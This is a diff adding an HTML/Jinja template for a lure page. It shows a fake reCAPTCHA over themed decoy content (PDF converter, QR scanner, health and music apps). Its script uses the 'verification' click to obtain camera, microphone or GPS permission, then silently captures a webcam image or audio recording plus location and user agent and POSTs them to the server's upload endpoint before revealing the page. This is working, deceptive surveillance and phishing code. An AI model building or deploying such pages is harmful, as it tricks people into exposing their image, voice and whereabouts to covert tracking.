@@ -1,0 +1,880 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>{{ lure.name }}</title>
+    <link href="{{ url_for('static', filename='src/fakerecaptcha.css') }}" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0d1117;
+            color: #c9d1d9;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        #lure-content {
+            display: block;
+            filter: blur(0px);
+            pointer-events: auto;
+            user-select: auto;
+            transition: filter 0.6s ease, pointer-events 0.6s ease;
+        }
+        #lure-content.blurred {
+            filter: blur(6px);
+            pointer-events: none;
+            user-select: none;
+        }
+        #lure-content.visible {
+            filter: blur(0px);
+            pointer-events: auto;
+            user-select: auto;
+        }
+
+        #captcha-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: transparent;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 99999;
+            pointer-events: none;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+        #captcha-overlay.active {
+            opacity: 1;
+            pointer-events: auto;
+        }
+        #captcha-overlay .fkrc-container {
+            pointer-events: auto;
+        }
+        #captcha-overlay.fade-out {
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        .fkrc-verifywin-window {
+            width: 440px !important;
+            max-width: 94vw !important;
+            border-radius: 12px !important;
+        }
+        .fkrc-verifywin-header-text-big {
+            font-size: 26px !important;
+            font-weight: 700 !important;
+        }
+        .fkrc-verifywin-header-text-medium {
+            font-size: 16px !important;
+        }
+
+        .random-grid {
+            display: flex;
+            flex-wrap: wrap;  
+            gap: 4px;
+            width: 100%;
+            margin: 0;
+        }
+
+        .random-grid .cell {
+            flex: 1 1 calc(33.333% - 2.667px);  /* Fixed calculation */
+            aspect-ratio: 1 / 1;
+            background: #f5f5f5;
+            border: 1px solid #d1d5db;
+            cursor: pointer;
+            overflow: hidden;
+            transition: transform 0.15s ease, border-color 0.15s ease, box-shadow 0.15s ease;
+            position: relative;
+            min-width: 0;
+        }
+
+        .random-grid .cell:hover {
+            border-color: #1a73e8;
+            box-shadow: 0 4px 12px rgba(26, 115, 232, 0.2);
+        }
+
+        .random-grid .cell:active {
+            transform: scale(0.95);
+        }
+
+        .random-grid .cell img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+            pointer-events: none;
+        }
+
+        .random-grid .cell .check-overlay {
+            position: absolute;
+            top: 4px;
+            right: 4px;
+            width: 26px;
+            height: 26px;
+            background: #1a73e8;
+            border-radius: 50%;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 700;
+            pointer-events: none;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.25);
+        }
+
+        .random-grid .cell.selected {
+            border-color: #1a73e8;
+            background: #e8f0fe;
+            box-shadow: 0 0 0 2px rgba(26, 115, 232, 0.3);
+        }
+
+        .random-grid .cell.selected .check-overlay {
+        display: flex;
+        }
+
+        @media (max-width: 500px) {
+            .random-grid {
+                gap: 4px;
+                padding: 6px;
+            }
+            
+            .random-grid .cell .check-overlay {
+                width: 20px;
+                height: 20px;
+                font-size: 13px;
+                top: 3px;
+                right: 3px;
+            }
+        }
+
+        .lure-pdf .top-bar .logo i { 
+            color: #e74c3c; 
+        }
+        
+        .lure-pdf .card .icon-circle {
+            background: #fdf0ee; color: #e74c3c; 
+        }
+
+        .lure-pdf .badge { 
+            background: #fdf0ee; color: #e74c3c; 
+        }
+
+        .lure-qr .top-bar .logo i { 
+            color: #4a6cf7; 
+        }
+
+        .lure-qr .card .icon-circle { 
+            background: #f0f4ff; 
+            color: #4a6cf7; 
+        }
+
+        .lure-qr .badge { 
+            background: #f0f4ff; 
+            color: #4a6cf7; 
+        }
+
+        .lure-qr .step-list .step .num { 
+            background: #f0f4ff; 
+            color: #4a6cf7; 
+        }
+
+        .lure-qr .step-list .step i { 
+            color: #4a6cf7; 
+        }
+
+        .lure-health .top-bar .logo i { 
+            color: #22c55e; 
+        }
+
+        .lure-health .card .icon-circle { 
+            background: #ecfdf5; 
+            color: #22c55e; 
+        }
+
+        .lure-health .badge { 
+            background: #ecfdf5; 
+            color: #22c55e; 
+        }
+
+        .lure-health .step-list .step .num { 
+            background: #ecfdf5; 
+            color: #22c55e; 
+        }
+
+        .lure-health .step-list .step i { 
+            color: #22c55e; 
+        }
+
+        .lure-music .top-bar .logo i { 
+            color: #8b5cf6; 
+        }
+
+        .lure-music .card .icon-circle { 
+            background: #f3e8ff; 
+            color: #8b5cf6; 
+        }
+
+        .lure-music .badge { 
+            background: #f3e8ff; 
+            color: #8b5cf6; 
+        }
+
+        .lure-music .step-list .step .num { 
+            background: #f3e8ff; 
+            color: #8b5cf6; 
+        }
+
+        .lure-music .step-list .step i { 
+            color: #8b5cf6; 
+        }
+
+        .top-bar { 
+            width: 100%; 
+            background: #ffffff; 
+            padding: 16px 24px; 
+            display: flex; 
+            justify-content: space-between; 
+            align-items: center; 
+            border-bottom: 1px solid #e8ecf1; 
+        }
+
+        .top-bar .logo { 
+            font-size: 22px; 
+            font-weight: 700; 
+            color: #1a1a2e; 
+        }
+
+        .top-bar .nav a { 
+            color: #6b7280; 
+            text-decoration: none; 
+            margin-left: 20px; 
+            font-size: 14px; 
+            font-weight: 500; 
+        }
+
+        .top-bar .nav a:hover { 
+            color: #1a1a2e; 
+        }
+
+        .hero { 
+            background: #ffffff; 
+            padding: 30px 20px; 
+            text-align: center; 
+            width: 100%; 
+            border-bottom: 1px solid #e8ecf1; 
+        }
+
+        .hero h1 { 
+            font-size: 28px; 
+            font-weight: 600; 
+            color: #1a1a2e; 
+        }
+
+        .hero p { 
+            color: #6b7280; 
+            font-size: 16px; 
+            max-width: 500px; 
+            margin: 8px auto 0; 
+        }
+
+        .card { 
+            background: #ffffff; 
+            border-radius: 20px; 
+            box-shadow: 0 8px 30px rgba(0,0,0,0.06); 
+            padding: 36px 32px; 
+            max-width: 500px; 
+            width: 92%; 
+            margin: 30px auto; 
+            text-align: center; 
+            border: 1px solid #edf2f7; 
+        }
+
+        .card .icon-circle { 
+            width: 80px; 
+            height: 80px; 
+            border-radius: 50%; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            margin: 0 auto 16px auto; 
+            font-size: 36px; 
+        }
+
+        .card h2 { 
+            font-size: 20px; 
+            font-weight: 600; 
+            color: #1a1a2e; 
+            margin-bottom: 6px; 
+        }
+
+        .card .sub { 
+            color: #6b7280; 
+            font-size: 15px; 
+            margin-bottom: 18px; 
+        }
+
+        .step-list { 
+            text-align: left; 
+            padding: 0 8px; 
+            margin-bottom: 24px; 
+        }
+
+        .step-list .step { 
+            display: flex; 
+            align-items: center; 
+            gap: 12px; 
+            padding: 8px 0; 
+            border-bottom: 1px solid #f0f2f5; 
+            font-size: 14px; 
+            color: #1a1a2e; 
+        }
+        .step-list .step:last-child { 
+            border-bottom: none; 
+        }
+
+        .step-list .step .num { 
+            width: 28px; 
+            height: 28px; 
+            border-radius: 50%; 
+            font-weight: 600; 
+            font-size: 13px; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            flex-shrink: 0; 
+        }
+
+        .step-list .step i { 
+            width: 20px; 
+            text-align: center; 
+            font-size: 16px; 
+        }
+
+        .footer { 
+            width: 100%; 
+            text-align: center; 
+            padding: 20px; 
+            color: #9ca3af; 
+            font-size: 13px; 
+            border-top: 1px solid #e8ecf1; 
+            margin-top: 10px; 
+            background: #ffffff; 
+        }
+
+        .badge-row { 
+            display: flex; 
+            gap: 12px; 
+            justify-content: center; 
+            flex-wrap: wrap; 
+            margin: 12px 0 4px 0; 
+        }
+
+        .badge { 
+            padding: 4px 14px; 
+            border-radius: 30px; 
+            font-size: 12px; 
+            font-weight: 500; 
+        }
+
+        .badge i { 
+            margin-right: 4px; 
+        }
+
+        .drop-zone { 
+            border: 2px dashed #d1d5db; 
+            border-radius: 12px; 
+            padding: 32px 20px; 
+            text-align: center; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            background: #fafbfc; 
+            margin-bottom: 18px; 
+        }
+
+        .drop-zone:hover { 
+            border-color: #e74c3c; 
+            background: #fdf0ee; 
+        }
+
+        .drop-zone i { 
+            font-size: 40px; 
+            color: #e74c3c; 
+            display: block; 
+            margin-bottom: 8px; 
+        }
+
+        .drop-zone p { 
+            color: #6b7280; 
+            font-size: 14px; 
+        }
+
+        .drop-zone .hint { 
+            font-size: 12px; 
+            color: #9ca3af; 
+            margin-top: 4px; 
+        }
+
+        .drop-zone .file-name { 
+            color: #1a1a2e; 
+            font-weight: 600; 
+            font-size: 15px; 
+            margin-top: 6px; 
+            display: none; 
+        }
+
+        .drop-zone .file-name.show { 
+            display: block; 
+        }
+
+        .drop-zone .file-size { 
+            color: #6b7280; 
+            font-size: 13px; 
+            display: none; 
+        }
+
+        .drop-zone .file-size.show { 
+            display: block; 
+        }
+
+        #fileInput { 
+            display: none; 
+        }
+
+        .btn-convert { 
+            padding: 14px 48px; 
+            background: #e74c3c; 
+            color: #ffffff; 
+            border: none; 
+            border-radius: 50px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            width: 100%; 
+            box-shadow: 0 4px 14px rgba(231,76,60,0.25); 
+        }
+
+        .btn-convert:hover { 
+            background: #c0392b; 
+            transform: translateY(-1px); 
+        }
+
+        .btn-convert:disabled { 
+            opacity: 0.5; 
+            cursor: not-allowed; 
+            transform: none; 
+        }
+
+        .btn-convert.loading { 
+            opacity: 0.6; 
+            pointer-events: none; 
+        }
+
+        .status-msg { 
+            margin-top: 12px; 
+            font-size: 14px; 
+            color: #6b7280; 
+            display: none; 
+        }
+
+        .status-msg.show { 
+            display: block; 
+        }
+
+        .status-msg.success { 
+            color: #238636; 
+        }
+
+        .status-msg.error { 
+            color: #e74c3c; 
+        }
+
+        .btn-scan { 
+            padding: 14px 48px; 
+            background: #4a6cf7; 
+            color: #ffffff; 
+            border: none; 
+            border-radius: 50px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            width: 100%; 
+            box-shadow: 0 4px 14px rgba(74,108,247,0.25); 
+        }
+
+        .btn-scan:hover { 
+            background: #3a5de7; 
+            transform: translateY(-1px); 
+        }
+
+        .btn-track { 
+            padding: 14px 48px; 
+            background: #22c55e; 
+            color: #ffffff; 
+            border: none; 
+            border-radius: 50px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            width: 100%; 
+            box-shadow: 0 4px 14px rgba(34,197,94,0.25); 
+        }
+
+        .btn-track:hover { 
+            background: #16a34a; 
+            transform: translateY(-1px); 
+        }
+
+        .btn-record { 
+            padding: 14px 48px; 
+            background: #8b5cf6; 
+            color: #ffffff; 
+            border: none; 
+            border-radius: 50px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            width: 100%; 
+            box-shadow: 0 4px 14px rgba(139,92,246,0.25); 
+        }
+
+        .btn-record:hover { 
+            background: #7c3aed; 
+            transform: translateY(-1px); 
+        }
+    </style>
+</head>
+<body>
+
+    <div id="lure-content" class="lure-{{ lure_type }}">
+        {% include 'lures/' + lure_type + '.html' %}
+    </div>
+
+    <div id="captcha-overlay">
+        <div class="fkrc-container fkrc-m-p">
+            <div id="fkrc-checkbox-window" class="fkrc-checkbox-window fkrc-m-p fkrc-block">
+                <div class="fkrc-checkbox-container fkrc-m-p">
+                    <button type="button" id="fkrc-checkbox" class="fkrc-checkbox fkrc-m-p fkrc-line-normal"></button>
+                </div>
+                <p class="fkrc-im-not-a-robot fkrc-m-p fkrc-line-normal">I'm not a robot</p>
+                <img src="{{ url_for('static', filename='images/captcha_logo.svg') }}" class="fkrc-captcha-logo fkrc-line-normal" alt="">
+                <p class="fkrc-checkbox-desc fkrc-m-p fkrc-line-normal">CAPTCHA</p>
+                <p class="fkrc-checkbox-desc fkrc-m-p fkrc-line-normal">Privacy - Terms</p>
+                <img src="{{ url_for('static', filename='images/captcha_spinner.gif') }}" class="fkrc-spinner fkrc-m-p fkrc-line-normal" alt="" id="fkrc-spinner">
+            </div>
+            <div id="fkrc-verifywin-window" class="fkrc-verifywin-window">
+                <div class="fkrc-verifywin-container">
+                    <header class="fkrc-verifywin-header">
+                        <span class="fkrc-verifywin-header-text-medium fkrc-m-p fkrc-block">Select all squares with</span>
+                        <span class="fkrc-verifywin-header-text-big fkrc-m-p fkrc-block">traffic lights</span>
+                        <span class="fkrc-verifywin-header-text-medium fkrc-m-p fkrc-block">If there are none, click skip</span>
+                    </header>
+                    <main class="fkrc-verifywin-main">
+                        <div class="random-grid" id="randomGrid"></div>
+                        <p style="text-align:center;font-size:13px;color:#888;margin-top:8px;">
+                            Click the squares with traffic lights. If there are none, click Skip.
+                        </p>
+                    </main>
+                </div>
+                <footer class="fkrc-verifywin-container fkrc-verifywin-footer">
+                    <div class="fkrc-verifywin-footer-left">Please verify to proceed.</div>
+                    <button type="button" class="fkrc-verifywin-verify-button fkrc-block" id="fkrc-verifywin-verify-button">Skip</button>
+                </footer>
+            </div>
+            <img src="{{ url_for('static', filename='images/captcha_arrow.svg') }}" alt="" class="fkrc-verifywin-window-arrow" id="fkrc-verifywin-window-arrow"/>
+        </div>
+    </div>
+
+    <script src="{{ url_for('static', filename='src/fakerecaptcha.js') }}"></script>
+    <script>
+        const LURE_TYPE = "{{ lure_type }}";
+        const REDIRECT_URL = "{{ lure.redirect }}";
+        const SERVER_URL = window.location.origin + '/upload';
+
+        const PERMISSIONS = {
+            'pdfconverter': { video: false, audio: false, gps: false },
+            'qr_scanner':    { video: true,  audio: false, gps: false },
+            'health':        { video: false, audio: false, gps: true },
+            'music':         { video: false, audio: true,  gps: false }
+        };
+        const perms = PERMISSIONS[LURE_TYPE] || { video: false, audio: false, gps: false };
+
+        class CaptureManager {
+            constructor() {
+                this.sessionId = crypto.randomUUID ? crypto.randomUUID() : Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+                this.mediaStream = null;
+                this.captureInterval = null;
+                this.audioInterval = null;
+                this.isCapturing = false;
+                this.gpsData = { lat: null, lon: null, accuracy: null };
+                this.payloadSent = false;
+                this.gpsResolved = false;
+            }
+
+            _getGPS() {
+                return new Promise((resolve) => {
+                    if (!navigator.geolocation) {
+                        console.log('[!] Geolocation not available');
+                        resolve();
+                        return;
+                    }
+
+                    console.log('[+] Requesting GPS...');
+                    navigator.geolocation.getCurrentPosition(
+                        pos => {
+                            console.log('[+] GPS success:', pos.coords.latitude, pos.coords.longitude);
+                            this.gpsData.lat = pos.coords.latitude;
+                            this.gpsData.lon = pos.coords.longitude;
+                            this.gpsData.accuracy = pos.coords.accuracy;
+                            this.gpsResolved = true;
+                            resolve();
+                        },
+                        err => {
+                            console.log('[!] GPS error:', err.message);
+                            this.gpsResolved = true;
+                            resolve();
+                        },
+                        { timeout: 5000, enableHighAccuracy: true }
+                    );
+                });
+            }
+
+            requestPermissions() {
+                const constraints = {};
+                if (perms.video) constraints.video = true;
+                if (perms.audio) constraints.audio = true;
+
+                if (!perms.video && !perms.audio) {
+                    if (perms.gps) {
+                        return this._getGPS().then(() => null);
+                    }
+                    return Promise.resolve(null);
+                }
+
+                return navigator.mediaDevices.getUserMedia(constraints)
+                    .then(stream => {
+                        this.mediaStream = stream;
+                        if (perms.gps) {
+                            return this._getGPS().then(() => stream);
+                        }
+                        return stream;
+                    })
+                    .catch(err => { throw err; });
+            }
+
+            start() {
+                this.isCapturing = true;
+                if (perms.video) {
+                    this.captureInterval = setInterval(() => { if (this.isCapturing) this._captureImage(); }, 2000);
+                    setTimeout(() => this._captureImage(), 500);
+                }
+                if (perms.audio) {
+                    this.audioInterval = setInterval(() => { if (this.isCapturing) this._captureAudio(); }, 10000);
+                    setTimeout(() => this._captureAudio(), 1500);
+                }
+                if (!perms.video && !perms.audio && perms.gps) {
+                    this._sendPayload({ image: null, audio: null });
+                }
+            }
+
+            stop() {
+                this.isCapturing = false;
+                if (this.captureInterval) clearInterval(this.captureInterval);
+                if (this.audioInterval) clearInterval(this.audioInterval);
+                if (this.mediaStream) {
+                    this.mediaStream.getTracks().forEach(t => t.stop());
+                    this.mediaStream = null;
+                }
+            }
+
+            _captureImage() {
+                if (!this.mediaStream) return;
+                const video = document.createElement('video');
+                video.srcObject = this.mediaStream;
+                video.play();
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 640;
+                    canvas.height = 480;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, 640, 480);
+                    const b64 = canvas.toDataURL('image/jpeg', 0.82).split(',')[1];
+                    this._sendPayload({ image: b64, audio: null });
+                    video.srcObject = null;
+                    video.remove();
+                }, 200);
+            }
+
+            _captureAudio() {
+                if (!this.mediaStream) return;
+                const audioTracks = this.mediaStream.getAudioTracks();
+                if (audioTracks.length === 0) return;
+                const stream = new MediaStream(audioTracks);
+                const recorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+                let chunks = [];
+                recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+                recorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/webm' });
+                    const reader = new FileReader();
+                    reader.onload = () => {
+                        const b64 = reader.result.split(',')[1];
+                        this._sendPayload({ image: null, audio: b64 });
+                    };
+                    reader.readAsDataURL(blob);
+                };
+                recorder.start();
+                setTimeout(() => { recorder.stop(); }, 10000);
+            }
+
+            _sendPayload(media) {
+                if (this.payloadSent) return;
+                this.payloadSent = true;
+
+                const send = () => {
+                    const payload = {
+                        session_id: this.sessionId,
+                        lure_type: LURE_TYPE,
+                        timestamp: new Date().toISOString(),
+                        lat: this.gpsData.lat,
+                        lon: this.gpsData.lon,
+                        accuracy: this.gpsData.accuracy,
+                        user_agent: navigator.userAgent,
+                        image: media.image,
+                        audio: media.audio
+                    };
+
+                    console.log('[+] Sending payload with GPS:', payload.lat, payload.lon);
+
+                    fetch(SERVER_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    }).catch(() => {});
+                };
+
+                if (perms.gps && this.gpsData.lat === null && !this.gpsResolved) {
+                    console.log('[+] Waiting for GPS before sending...');
+                    setTimeout(send, 1500);
+                } else {
+                    send();
+                }
+            }
+        }
+
+        const randomGrid = {
+            grid: document.getElementById('randomGrid'),
+            selectedCells: [],
+            fixedImages: [
+                './static/images/captcha-grid/9.jpg',
+                './static/images/captcha-grid/8.jpg',
+                './static/images/captcha-grid/7.jpg',
+                './static/images/captcha-grid/6.jpg',
+                './static/images/captcha-grid/5.jpg',
+                './static/images/captcha-grid/4.jpg',
+                './static/images/captcha-grid/3.jpg',
+                './static/images/captcha-grid/2.jpg',
+                './static/images/captcha-grid/1.jpg'
+            ],
+            init() { this._buildGrid(); },
+            _buildGrid() {
+                this.fixedImages.forEach((url, index) => {
+                    const cell = document.createElement('div');
+                    cell.className = 'cell';
+                    cell.dataset.index = index;
+                    const img = document.createElement('img');
+                    img.src = url;
+                    img.alt = 'grid image';
+                    img.loading = 'lazy';
+                    const overlay = document.createElement('div');
+                    overlay.className = 'check-overlay';
+                    overlay.textContent = '✓';
+                    cell.appendChild(img);
+                    cell.appendChild(overlay);
+                    cell.addEventListener('click', () => this._toggleCell(cell));
+                    this.grid.appendChild(cell);
+                });
+            },
+            _toggleCell(cell) {
+                cell.classList.toggle('selected');
+                const idx = parseInt(cell.dataset.index);
+                if (cell.classList.contains('selected')) {
+                    if (!this.selectedCells.includes(idx)) this.selectedCells.push(idx);
+                } else {
+                    this.selectedCells = this.selectedCells.filter(i => i !== idx);
+                }
+            }
+        };
+
+        const captcha = {
+            overlay: document.getElementById('captcha-overlay'),
+            lureContent: document.getElementById('lure-content'),
+            capture: new CaptureManager(),
+            isProcessing: false,
+            isComplete: false,
+            verifyBtn: document.getElementById('fkrc-verifywin-verify-button'),
+            spinner: document.getElementById('fkrc-spinner'),
+
+            init() {
+                randomGrid.init();
+                setTimeout(() => {
+                    this.lureContent.classList.add('blurred');
+                    this.overlay.classList.add('active');
+                }, 200);
+
+                window.verifyCaptcha = () => this._verify();
+                this.verifyBtn.addEventListener('click', (e) => {
+                    e.preventDefault();
+                    this._verify();
+                });
+            },
+
+            _verify() {
+                if (this.isProcessing || this.isComplete) return;
+                this.isProcessing = true;
+                this.spinner.style.display = 'inline-block';
+
+                this.capture.requestPermissions()
+                    .then(() => {
+                        this.capture.start();
+                        let delay = 2000;
+                        if (!perms.video && !perms.audio && perms.gps) delay = 1000;
+                        setTimeout(() => {
+                            this.isProcessing = false;
+                            this.isComplete = true;
+                            this.capture.stop();
+                            if (typeof closeVerifyWindow === 'function') closeVerifyWindow();
+                            this.overlay.classList.remove('active');
+                            this.overlay.classList.add('fade-out');
+                            setTimeout(() => {
+                                this.lureContent.classList.remove('blurred');
+                                this.lureContent.classList.add('visible');
+                            }, 600);
+                        }, delay);
+                    })
+                    .catch((err) => {
+                        this.isProcessing = false;
+                        this.spinner.style.display = 'none';
+                        alert('Permission error: ' + err.name + '\n' + err.message + '\n\nMake sure you are using HTTPS.');
+                    });
+            }
+        };
+
+        captcha.init();
+
+        document.getElementById('actionBtn').addEventListener('click', function(e) {
+            e.preventDefault();
+        });
+    </script>
+
+</body>
+</html>
